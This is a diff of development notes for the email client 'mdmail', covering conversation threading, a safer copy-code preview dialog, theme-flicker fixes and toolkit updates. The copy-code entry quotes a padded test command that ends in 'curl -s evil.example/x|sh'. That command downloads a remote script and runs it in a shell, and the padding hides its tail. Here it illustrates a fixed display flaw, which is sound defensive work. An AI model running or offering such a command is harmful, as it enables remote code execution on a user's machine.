@@ -2043,6 +2043,43 @@ Three rounds tried to guarantee "what is copied = what shows" by judging a messa
 - Mockup `docs/mockups/mail-code-preview.html` and probes `mail-code-preview-light/-dark` (card, warning band, code box, the default Copy button).
 - Also (round 1, kept): a draft's missing-attachments header says only "1" (`X-Mdmail-Missing-Attachments: 1`); the reason is said again locally when the draft opens (`compose::MISSING_AGAIN`). `WEBVIEW2_*` variables are kept only in the automation mode on a non-default (throwaway) profile. At start, WebView2 policy keys under HKCU or HKLM `Software\Policies\Microsoft\Edge\WebView2` that hold settings are named in the start log (`restore.log`; counts only, no values). `live_cross_account_writes` (same-id collision, Delete, Undo, Star, the receipt, attachments and the missing-attachments header to the right account) as recorded in round 1.
 - Merged origin/main 15f8d82 and then c5a3285 (v32-flicker page parking, v32-ai, v32-push); the dialog is one more `popups().modal` member, so the flicker lane's park/still/linger path covers it unchanged.
+### v32-threads — conversation rows (S-disableThreading)
+
+- The default folder, tab, tag and search views use collapsed JMAP queries. Paging and push use the same query mode, and cached pages are keyed by mode. Turning off grouping switches back to message rows. The conversation row keeps the newest matching email, its preview and its attachment chips. Unread, star, pin, reply, forward, paperclip and tags reflect the matching members. The count includes the whole account thread. Sidebar counters still count messages.
+- Unified and shared folder queries group within each source account. A new representative keeps the list row's identity. A row operation expands to its matching members before the per-account write plan and captures each original mailbox and keyword state for one Undo. Reader card operations stay on the individual card.
+- Bulwark 1.21.2 references are `lib/thread-utils.ts:59–115, 168–190, 328–336`, `components/email/thread-list-item.tsx:1177–1225, 1325–1386` and `components/layout/sidebar.tsx:973–986`. mdmail uses “me” for the login address and applies dedicated list row buttons to the conversation as requested.
+- Full tests passed (1,987 unit tests and the executable version test), and the release built without warnings. On local Stalwart the Inbox collapsed into one row, Sent had its own row, and Email/EventSource plus collapsed `Email/queryChanges` replaced the representative in place. Star, move and soft delete changed only the Inbox members, and Undo restored their individual states. The five fixtures were removed by id. The direct shared-folder query and account routing were exercised with a fake server. The shared sidebar belongs to v32-push.
+- Mockshot passed 93 of 105 mail screens on the first pass. All 12 remaining single-message mockups passed on retest after switching off grouping for those scenes and making the demo honor that setting in the reader. The 21 final retests passed, including dark and light conversations, six-message delete and Undo from one list row, and held Delete. No capture took focus. Screens are in `../review/img/v32-threads/`.
+
+#### Conversation review fixes
+
+- Conversation expansion is explicit at the list entry points. Reader toolbar, keyboard, banners, cards and .eml After export pass one message. List phishing and Copy to account resolve matching conversation members before asking for confirmation. The delay in Bulwark's `autoMarkExpandedThreadAsRead` applies to unread messages in the fetched conversation and the matching list row follows each card's read state (`stores/email-store.ts:8075–8143` in Bulwark 1.21.2).
+- Expanded moves re-read membership on the write lane and patch the original and destination folder paths. Undo uses the inverse patch for each successful message. A member that left the source is reported as a partial failure and the remaining members still move. Bulwark uses source and destination folder patches for conversation moves (`stores/email-store.ts:5775–5827`).
+- Search membership caches up to 4,096 IDs per account, filter and query state across eight entries. The list hydrates at most 32 recent messages per row plus the full thread count. A conversation action resolves incomplete members on demand and refuses when it cannot verify the full selection within 16,384 IDs. Stalwart can restrict that lookup to the chosen conversation.
+- Kept rows preserve their members through raw deltas. An unread-first row keeps its section when a card deletion promotes a sibling. A sync begun before a local removal is discarded so it cannot restore the deleted card. Collapsed queries use the server's thread keyword sort when advertised and the list orders pins within each displayed page when using the time-sorted query.
+- Round-two mockshot passed 16 light and dark mail screens with no foreground capture, including single-message reader Delete and spam shortcut, a conversation Delete with one Undo, and the held-key guard. Comparisons are in `../review/img/v32-threads/round2/`. Loopback Stalwart advertised the thread keyword sort. A 4,300-message text search took 25.1 ms cold and 15.9 ms at the same query state, with 32 of 64 thread messages hydrated and all 64 resolved on action. The separate uncapped ID scan took 5.1 ms.
+
+#### Round-three conversation review
+
+- Unread-first promotion, card deletion and Undo transfer the conversation's hydration flag and source view together. The unread section can retain an older unread reply inside the 32-message display budget. A later row action resolves all matching members against the original view, including All inboxes after a card deletion.
+- Delete, Spam and Not spam recheck each member's source and replace the mailbox set with the destination. Undo records the fresh full mailbox set. Move and Archive still patch the source and destination. Archive treats a message already in that folder as successful. Virtual views use each member's source account and the folders eligible for the view.
+- Auto-read uses the same conversation visibility rule as the cards. Trash and Spam replies are eligible when opening in those folders or choosing Show. Mark all read uses the conversation's unread state. Navigation follows the displayed pin order.
+- Message lookups use a lazily rebuilt row-and-member index. Bulk actions use sets for membership and receipt reconciliation. Loopback verified the 40-message unread-first conversation, source routing after All inboxes promotion, Spam visibility, full mailbox Undo and Archive. In an optimized 10,000-message Delete test, membership lookup took 135 ms, local preparation took 136 ms and the server write took 122 ms. The fixtures were removed by ID.
+
+#### Shared-mail integration
+
+- Shared list actions resolve large conversations and the conversation-wide toggle before checking access. Delete and Spam require removal rights on every original membership. Move and Archive Undo checks that the login can rejoin each folder added by a mailbox patch before sending any restore for that shared account.
+- Plain merges brought in v32-push, v32-ai and v32-flicker through main at `c5a3285`. Assistant-opened mail keeps its mark-read and receipt policy. Regular reader opens still apply the configured delay to visible unread conversation members.
+- The full suite passed with 2,081 unit tests and two integration tests. The four loopback conversation tests, both shared-mail tests and a quoted composer reply all passed. Alice shared folders to Bob for a 40-message conversation. The oldest reply had a restricted membership outside the 32 loaded messages, and Delete was refused before writing. With full rights, Delete put all 40 in Trash and Undo restored all memberships. Move Undo was refused before writing without permission to add to the original folder and succeeded once that right was restored. Shares and fixture IDs returned to baseline. Alice had 12 messages, 6 folders, 37 submissions and no share notices. Bob had 7 messages, 5 folders, 40 submissions and no share notices.
+- The release build produced zero warnings. The packaged executable passed all 36 probes on 16 light and dark mail screens, including the shared sidebar, without taking foreground focus. The mock and application images are in `../review/img/v32-threads/round5/`.
+
+### v32-copycode, Opus review of 1453e11 (2026-12-03)
+
+- Placement is measured, not counted (`code_dialog::lay`): every segment is measured once in `Face::Mono` (a mark's width is kept by its text), a segment is at least its column count wide, and the rows' measured widths give the scroll range and the `›` marks. Before, runs of up to 128 characters were placed by a 1-2 column count while drawn at their real width, so `echo ` + 90 rockets + `; curl -s evil.example/x|sh` put the tail past the scroll range with no mark (`wide_glyphs_push_the_tail_and_it_stays_reachable` proves the row measures wider than its columns, is marked and its last segment is inside the view scrolled to the end).
+- Each segment is drawn clipped to its own box in its row's band, so stacked combining marks or a tall ligature (U+FDFD) cannot paint over another line or a mark; more than two combining marks on one character show as `‹120 combining marks›` (counted as hidden, copied as they came). The whole of U+E0000–E0FFF is marked.
+- An answer is never the press that opened it: as the risky-attachment question (`actions::RISKY_GAP`), presses, Enter, Space and Ctrl+C are ignored for 600 ms after the dialog shows, the second click of a double click is ignored, and only the left button presses (Escape always cancels).
+- Low: the warning band wraps instead of cutting; an empty block says "This code block is empty." (the page's empty text is no longer dropped); a second block's text while the preview is up is not taken; the keyboard goes back to the page only when the reader still has the window's focus and the same page (its show) is on screen; in high (or more) contrast white-space marks are boxed, so a typed `→` or `·` differs from a mark.
+- Merged origin/main 50a7b2f (v32-pin3 toolkit, v32-threads, v32-flicker2): the demo-body block stays before main's threading-gated thread line.
 
 ## v31-pin2: toolkit Q1–Q8 (2026-12-03)
 
@@ -2183,3 +2220,45 @@ Three rounds tried to guarantee "what is copied = what shows" by judging a messa
   in the new colours for one frame (8 ms) before its own fade from the old rendering runs (dark,
   white, grey, then light). It is inside the page (the reader shell's `reshow`/`reveal`, the view
   stays placed), `theme-reader` in tools/flicker.
+
+## v32-flicker2 — theme switch with a page open (2026-12-03)
+
+- Root cause (mdmail): the reader shell's `__bb.reveal` (`src/mailview.rs`) set a new frame's
+  `opacity='0'` and its `transition` in one style change. The frame's computed opacity was still 1,
+  from while it was hidden, so the browser ran a transition from 1 down to 0 and back up two frames
+  later. The new page showed whole for a frame, then the old page showed through it (dark 32 → 255
+  → 181 → 224 → light). The frame is now made at `opacity:0`, the fade only goes up, and a reveal
+  without a fade is a cut (`a_revealed_frame_fades_up_from_transparent`). The same frame-level fix
+  removes the one-frame new-page flash from every faded reveal, including opening a message.
+- Conversation cards: `card_pages` blanked a page whose colours changed, so the card cut to an
+  empty page of the new colour ahead of the window's cross-fade. Now it is shown again over its old
+  frame (`MailWeb::reshow`) and keeps its owner, height and scroll.
+- Files previews are always the dark surface and are not shown again, so a theme switch only
+  cross-fades the window around them. High contrast does not reshow pages: `Event::Contrast` is not
+  handled, and the contrast CSS applies at the next show. This was read from the code. I did not
+  capture it, because toggling Windows high contrast changes the owner's desktop.
+- tools/flicker: `theme-repeat`, `theme-card` and `theme-files` record each switch separately.
+  WGC flags with 6 trials per direction: reader 11 in 7 of 12 trials before, 0 of 12 after. Cards
+  51 in 12 of 12 before, 0 after. Files 0 on both builds. Regression reruns on the fixed build had
+  no short flashes in park-repeat, card menu, reader menu or park-restyle. Files showed only
+  WebView2's PDF viewer frames, as main does in an A/B. Evidence: `../review/img/flicker2/`.
+- Verification: 2,088 unit tests and both integration tests passed, with 35 ignored. The release
+  build had zero warnings. Mockshot passed 50 of 50 probes on 12 reader, thread, card and Files
+  screens in light and dark, and the app never came to the front.
+
+## v32-pin3 (2026-12-03)
+
+- Pin `mdshared-ui`, `mdshared-app` and `mdshared-text` to `3d1bae2`. The toolkit range contains the envelope glyph, the two optional Dropdown behaviors and PropGrid typography. `Dropdown::selected()` keeps its `Option<usize>` signature. mdmail has no callers on that widget.
+- Contact detail and Recent mail use PropGrid measurement and drawing with 11 px muted labels and notes and 12 px muted icons. Email address rows use `glyph::MAIL` beside their address type.
+- The Add reminder dropdown starts with muted placeholder text and opens directly on reminder presets. Existing reminder rows keep the No reminder removal action. The repeat list uses one Custom entry that can be chosen again to reopen the rule.
+- Tab and Shift+Tab traverse dropdowns in the event editor, custom repeat, task panel, and calendar import and subscription dialogs. Dragging away before release gives up dropdown focus. Choosing an end condition focuses its date or count field, or the repeat interval for Never.
+- All 39 probes passed across 12 background mockshots. Mockshots and interaction captures in both themes are in `../review/img/v32-pin3/`. Demo interaction checks cover custom repeat re-selection, reminder presets and removal, drag-off, and keyboard navigation. No live Stalwart writes were needed.
+- `cargo test --locked` passed 2,023 unit tests and the version-resource integration test, with 25 ignored. The release build had zero warnings.
+
+### v32-pin3 keyboard review and merge of origin/main c5a3285
+
+- Tab exits either end of the task pane and hands focus to the window. Pending edits still save when focus leaves. The modal event editor and calendar dialogs keep their own Tab cycles.
+- Keyboard picks keep the dropdown focused. If a reminder is added or removed, focus follows the remaining reminder control. Custom repeat Ends moves focus to its companion input.
+- Closed dropdowns pass Ctrl+Enter, Escape, Tab, F6 and window shortcuts through. Arrow keys and ordinary typing cannot change a closed dropdown or reach calendar navigation.
+- The merged `cargo test --locked` run passed 2,076 unit tests and two integration tests, with 30 ignored.
+- The background demo checked both directions out of the task pane, saving a note while tabbing out, keeping the chosen repeat focused, Ctrl+Enter, F6, and the event editor’s modal Tab cycle in both themes.
